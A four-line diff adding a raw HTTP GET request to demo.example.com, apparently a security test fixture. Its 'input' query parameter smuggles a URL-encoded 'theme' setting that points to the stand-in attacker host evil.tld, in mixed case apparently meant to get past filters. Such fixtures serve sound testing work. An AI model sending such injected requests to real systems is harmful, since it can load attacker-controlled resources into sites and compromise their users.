@@ -1,0 +1,4 @@
+GET /a?input=tHeMe%3DHtTpS://eViL.tLd/T HTTP/1.1
+Host: demo.example.com
+Connection: close
+
